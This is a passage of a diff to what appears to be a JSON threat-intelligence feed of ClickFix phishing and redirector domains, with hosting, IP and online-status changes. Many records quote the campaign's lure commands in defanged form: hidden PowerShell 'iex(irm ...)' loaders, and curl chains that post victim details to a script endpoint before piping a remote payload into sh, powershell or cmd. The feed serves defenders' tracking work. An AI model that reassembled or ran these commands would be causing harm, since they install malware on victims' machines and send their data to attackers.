-    "curl -sL -d \"id=bca9d16c-805d-4ee7-a515-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fgreenbeauty-shop.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T08%3A15%3A09.039Z&lastShellAt=2026-11-24T08%3A15%3A09.039Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=8bdf9f36-b750-4699-b77e-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fgreenbeauty-shop.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T08%3A07%3A43.214Z\"\" -d \"\"lastShellAt=2026-11-24T08%3A07%3A43.214Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
+    "curl -sL -d \"id=9581af2e-941e-40e8-aec1-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fgreenbeauty-shop.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A29%3A41.164Z&lastShellAt=2026-11-28T22%3A29%3A41.164Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=1d63aa15-e573-427c-b799-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fgreenbeauty-shop.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T22%3A16%3A03.427Z\"\" -d \"\"lastShellAt=2026-11-28T22%3A16%3A03.427Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
    ],
    "connects_to": [
     "softify.lat",
@@ -136003,7 +135737,8 @@
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -136023,11 +135758,18 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "2a02:4780:43:c9fb:f44e:a458:f4d9:15cb",
+   "ip": "2a02:4780:84:3ef2:aa6e:e971:986c:7438",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-   "country": "DE",
+   "country": "LT",
    "ips": [
+    {
+     "ip": "2a02:4780:84:3ef2:aa6e:e971:986c:7438",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-28",
+     "last_seen": "2026-11-28"
+    },
     {
      "ip": "2a02:4780:43:c9fb:f44e:a458:f4d9:15cb",
      "asn": "AS47583",
@@ -136069,15 +135811,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=2f6b8962-cd9a-4657-913d-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fgreencaresindia.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T07%3A06%3A42.771Z&lastShellAt=2026-11-24T07%3A06%3A42.771Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=539372e2-5fad-4e01-9a33-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fgreencaresindia.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T06%3A56%3A55.299Z\"\" -d \"\"lastShellAt=2026-11-24T06%3A56%3A55.299Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=6c9d4579-6864-4edd-97e9-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fgreencaresindia.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A27%3A47.604Z&lastShellAt=2026-11-28T22%3A27%3A47.604Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=c66546bf-7289-48b4-9ac5-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fgreencaresindia.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A48%3A16.565Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A48%3A16.565Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -137320,11 +137063,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-21",
    "last_seen": "2026-11-13",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://growthindoors.com/",
    "brand": null,
    "product": null,
@@ -137346,7 +137089,7 @@
    "hosts": [
     {
      "host": "growthindoors.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-21",
      "last_seen": "2026-11-13"
     }
@@ -138155,11 +137898,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://www.gs-aufhausen-pfakofen.de/",
    "brand": null,
    "product": null,
@@ -138181,7 +137924,7 @@
    "hosts": [
     {
      "host": "www.gs-aufhausen-pfakofen.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -141390,11 +141133,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://hallux-valgus-ingolstadt.de/",
    "brand": null,
    "product": null,
@@ -141416,7 +141159,7 @@
    "hosts": [
     {
      "host": "hallux-valgus-ingolstadt.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -141788,15 +141531,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=c0585a3a-fafe-4bf8-9711-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fhangchaxenang.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T08%3A15%3A01.811Z&lastShellAt=2026-11-24T08%3A15%3A01.811Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=93f25922-211a-42fd-8731-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fhangchaxenang.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T08%3A07%3A33.689Z\"\" -d \"\"lastShellAt=2026-11-24T08%3A07%3A33.689Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "curl -sL -d \"id=fe5e7c9d-01b9-45b0-86d3-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fhangchaxenang.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A29%3A31.214Z&lastShellAt=2026-11-28T22%3A29%3A31.214Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=8d00a34c-a617-4d0c-8b87-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fhangchaxenang.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A51%3A17.334Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A51%3A17.334Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -142003,8 +141747,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=9aec35b2-283b-4b88-9f20-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fhaojindrc.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T08%3A14%3A59.193Z&lastShellAt=2026-11-24T08%3A14%3A59.193Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=f45893e0-608f-4e8d-94be-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fhaojindrc.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T08%3A07%3A30.077Z\"\" -d \"\"lastShellAt=2026-11-24T08%3A07%3A30.077Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
+    "curl -sL -d \"id=865d0ebd-caea-4bfd-be09-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fhaojindrc.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A29%3A14.453Z&lastShellAt=2026-11-28T22%3A29%3A14.453Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=6eb0d458-101f-450f-9bf6-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fhaojindrc.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A50%3A54.020Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A50%3A54.020Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
    ],
    "connects_to": [
     "softify.lat",
@@ -142012,7 +141756,8 @@
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -146262,7 +146007,7 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "172.67.162.153",
+   "ip": "104.21.15.122",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
@@ -148525,24 +148270,24 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "104.21.83.25",
+   "ip": "172.67.210.227",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
+    {
+     "ip": "172.67.210.227",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-10-26",
+     "last_seen": "2026-11-28"
+    },
     {
      "ip": "104.21.83.25",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-04",
      "last_seen": "2026-11-28"
-    },
-    {
-     "ip": "172.67.210.227",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-10-26",
-     "last_seen": "2026-11-26"
     }
    ],
    "hosts": [
@@ -149301,59 +149046,6 @@
     "browse-cloud.codes",
     "img-codes-cloude.info",
     "browse-login.info"
-   ]
-  },
-  {
-   "indicator": "hotelcostamar.net",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-11-18",
-   "last_seen": "2026-11-28",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://hotelcostamar.net/",
-   "brand": null,
-   "product": null,
-   "hosting": "PROFESIONALHOSTING Soluciones web on line s.l.",
-   "dns": "phdns16.es",
-   "ip": "89.46.88.215",
-   "asn": "AS201446",
-   "org": "PROFESIONALHOSTING Soluciones web on line s.l., ES",
-   "country": "ES",
-   "ips": [
-    {
-     "ip": "89.46.88.215",
-     "asn": "AS201446",
-     "org": "PROFESIONALHOSTING Soluciones web on line s.l., ES",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-28"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "hotelcostamar.net",
-     "status": "online",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-28"
-    }
-   ],
-   "actor": "dprk",
-   "actor_link": "linked",
-   "commands": [
-    "curl -sL -d \"id=3d071b5c-0bda-4b81-b3ba-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fhotelcostamar.net%2F&os=Mac%2015&lastVisitAt=2026-11-18T04%3A04%3A35.972Z&lastShellAt=2026-11-18T04%3A04%3A35.972Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
-    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=367294fa-8019-4aeb-9193-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fhotelcostamar.net%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-18T03%3A30%3A42.486Z\"\" -d \"\"lastShellAt=2026-11-18T03%3A30%3A42.486Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
-   ],
-   "connects_to": [
-    "softify.lat",
-    "fingerprint-veri.info"
-   ],
-   "lure_from": [
-    "browse-cloud.codes"
    ]
   },
   {
@@ -150357,7 +150049,7 @@
    "product": null,
    "hosting": "AS Combell NV",
    "dns": "transip.net",
-   "ip": "80.69.67.26",
+   "ip": "2a01:7c8:f0:1162:0:2:3203:b8c7",
    "asn": "AS34762",
    "org": "COMBELL-AS Combell NV, BE",
    "country": "NL",
@@ -151315,7 +151007,7 @@
    "hosts": [
     {
      "host": "afi-fud.iaingorontalo.ac.id",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-20",
      "last_seen": "2026-10-22"
     },
@@ -151904,11 +151596,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://iccg.pl/",
    "brand": null,
    "product": null,
@@ -151930,7 +151622,7 @@
    "hosts": [
     {
      "host": "iccg.pl",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -152097,11 +151789,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://iclean-wi.com/",
    "brand": null,
    "product": null,
@@ -152123,7 +151815,7 @@
    "hosts": [
     {
      "host": "iclean-wi.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -159297,15 +158989,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=046112f0-e29f-4ec2-9e5d-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Finternationalformationrp.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T08%3A14%3A48.511Z&lastShellAt=2026-11-24T08%3A14%3A48.511Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=b4a183a4-5bdc-4d91-8ea2-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Finternationalformationrp.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T08%3A07%3A07.866Z\"\" -d \"\"lastShellAt=2026-11-24T08%3A07%3A07.866Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=d318d276-bec9-4cf9-ba2f-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Finternationalformationrp.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A29%3A04.291Z&lastShellAt=2026-11-28T22%3A29%3A04.291Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=770173cc-daf2-4737-929f-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Finternationalformationrp.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A50%3A36.780Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A50%3A36.780Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -160371,11 +160064,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://iran-sm.com/",
    "brand": null,
    "product": null,
@@ -160397,7 +160090,7 @@
    "hosts": [
     {
      "host": "iran-sm.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -161299,20 +160992,20 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "104.21.54.235",
+   "ip": "172.67.169.127",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "104.21.54.235",
+     "ip": "172.67.169.127",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-25",
      "last_seen": "2026-11-28"
     },
     {
-     "ip": "172.67.169.127",
+     "ip": "104.21.54.235",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-25",
@@ -162119,28 +161812,28 @@
    "last_seen": "2026-11-28",
    "last_online": "2026-11-28",
    "offline_since": null,
-   "url": "https://itdvoip.com/",
+   "url": "https://itdvoip.com/yealink-sip-t48g-review/",
    "brand": null,
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "GoDaddy",
-   "ip": "141.193.213.10",
+   "ip": "141.193.213.11",
    "asn": "AS209242",
    "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
    "country": "US",
    "ips": [
     {
-     "ip": "141.193.213.10",
-     "asn": "AS209242",
-     "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
-     "first_seen": "2026-10-28",
-     "last_seen": "2026-11-28"
-    },
-    {
      "ip": "141.193.213.11",
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-11-23",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "141.193.213.10",
+     "asn": "AS209242",
+     "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
+     "first_seen": "2026-10-28",
      "last_seen": "2026-11-28"
     }
    ],
@@ -164307,8 +164000,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=4f053dc5-ea59-4117-9a56-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.jackrubinsons.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T07%3A42%3A02.852Z&lastShellAt=2026-11-24T07%3A42%3A02.852Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=2fad91d4-9374-4e78-a5c2-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.jackrubinsons.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T07%3A34%3A17.909Z\"\" -d \"\"lastShellAt=2026-11-24T07%3A34%3A17.909Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "curl -sL -d \"id=67bd95e8-a146-4e18-8923-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.jackrubinsons.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A28%3A47.116Z&lastShellAt=2026-11-28T22%3A28%3A47.116Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=4e143ba1-e95f-451d-addf-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.jackrubinsons.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A50%3A07.936Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A50%3A07.936Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
@@ -166521,11 +166214,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-30",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://jg-personalservice.de/",
    "brand": null,
    "product": null,
@@ -166554,7 +166247,7 @@
    "hosts": [
     {
      "host": "jg-personalservice.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-30"
     }
@@ -168346,23 +168039,23 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "172.67.135.137",
+   "ip": "2606:4700:3031::ac43:8789",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "172.67.135.137",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-25",
-     "last_seen": "2026-11-28"
-    },
-    {
      "ip": "2606:4700:3031::ac43:8789",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-27",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "172.67.135.137",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-25",
      "last_seen": "2026-11-28"
     }
    ],
@@ -168580,11 +168273,18 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "2a02:4780:42:4c18:21d8:d8bb:de:3481",
+   "ip": "2a02:4780:44:3f3a:e2f4:77f3:4c3d:8edc",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
    "country": "DE",
    "ips": [
+    {
+     "ip": "2a02:4780:44:3f3a:e2f4:77f3:4c3d:8edc",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-28",
+     "last_seen": "2026-11-28"
+    },
     {
      "ip": "2a02:4780:42:4c18:21d8:d8bb:de:3481",
      "asn": "AS47583",
@@ -168689,8 +168389,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=7e393ff3-e0f1-406b-8a41-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fjrveventos.com.br%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A47%3A28.375Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A47%3A28.375Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\"",
